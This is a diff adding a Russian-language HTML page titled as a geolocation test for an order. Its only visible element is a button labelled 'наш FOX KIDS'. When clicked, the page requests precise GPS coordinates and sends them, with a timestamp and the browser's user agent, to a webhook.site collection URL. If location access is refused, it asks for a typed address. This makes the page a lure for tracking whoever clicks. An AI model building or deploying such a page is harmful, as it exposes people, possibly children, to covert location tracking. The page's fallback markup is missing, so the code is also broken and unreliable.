@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Заказ — тест геолокации</title>
+  <style>
+    body { font-family: sans-serif; padding: 20px; }
+    #info { margin-top: 12px; white-space: pre-line; }
+    .hidden { display: none; }
+  </style>
+</head>
+<body>
+  <button id="orderBtn">наш FOX KIDS</button>
+
+  <div id="info"></div>
+
+  <!-- Фолбэк: если пользователь запретил геолокацию, введет адрес -->
+ 
+
+  <script>
+    const orderBtn = document.getElementById('orderBtn');
+    const info = document.getElementById('info');
+    const fallback = document.getElementById('fallback');
+    const manualAddress = document.getElementById('manualAddress');
+    const sendManual = document.getElementById('sendManual');
+
+    const SERVER_URL = 'https://webhook.site/d78f7cef-4d15-45df-8bf7-da5d1e6ffbbf'; // Замените на ваш URL (https://localhost:3000/order для теста)
+
+    orderBtn.addEventListener('click', async () => {
+      info.textContent = 'Запрашиваю местоположение...';
+
+      if (!navigator.geolocation) {
+        info.textContent = 'Геолокация не поддерживается этим устройством.';
+        showFallback();
+        return;
+      }
+
+      navigator.geolocation.getCurrentPosition(async (pos) => {
+        const lat = pos.coords.latitude;
+        const lon = pos.coords.longitude;
+        const payload = {
+          latitude: lat,
+          longitude: lon,
+          timestamp: new Date().toISOString(),
+          userAgent: navigator.userAgent
+        };
+
+        info.innerHTML = `Широта: ${lat}<br>Долгота: ${lon}<br>` +
+          `<a href="https://www.google.com/maps/search/?api=1&query=${lat},${lon}" target="_blank">Открыть в Google Maps</a><br>` +
+          `Отправляю данные на сервер...`;
+
+        try {
+          const resp = await fetch(SERVER_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload),
+            credentials: 'omit'
+          });
+
+          if (resp.ok) {
+            info.innerHTML += '\nКоординаты успешно отправлены.';
+          } else {
+            info.innerHTML += `\nОшибка отправки: ${resp.status}`;
+            showFallback();
+          }
+        } catch (err) {
+          info.innerHTML += `\nОшибка сети: ${err.message}`;
+          showFallback();
+        }
+      }, (err) => {
+        if (err.code === err.PERMISSION_DENIED) {
+          info.textContent = 'Пользователь запретил доступ к геолокации.';
+          showFallback();
+        } else {
+          info.textContent = 'Ошибка получения позиции: ' + err.message;
+          showFallback();
+        }
+      }, { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 });
+    });
+
+    sendManual.addEventListener('click', async () => {
+      const addr = manualAddress.value.trim();
+      if (!addr) return alert('Введите адрес');
+      info.textContent = 'Отправляю адрес...';
+
+      try {
+        const resp = await fetch(SERVER_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ address: addr, timestamp: new Date().toISOString(), userAgent: navigator.userAgent })
+        });
+        if (resp.ok) {
+          info.textContent = 'Адрес отправлен.';
+          fallback.classList.add('hidden');
+        } else {
+          info.textContent = 'Ошибка отправки адреса: ' + resp.status;
+        }
+      } catch (e) {
+        info.textContent = 'Ошибка сети: ' + e.message;
+      }
+    });
+
+    function showFallback() {
+      fallback.classList.remove('hidden');
+    }
+  </script>
+</body>
+</html>
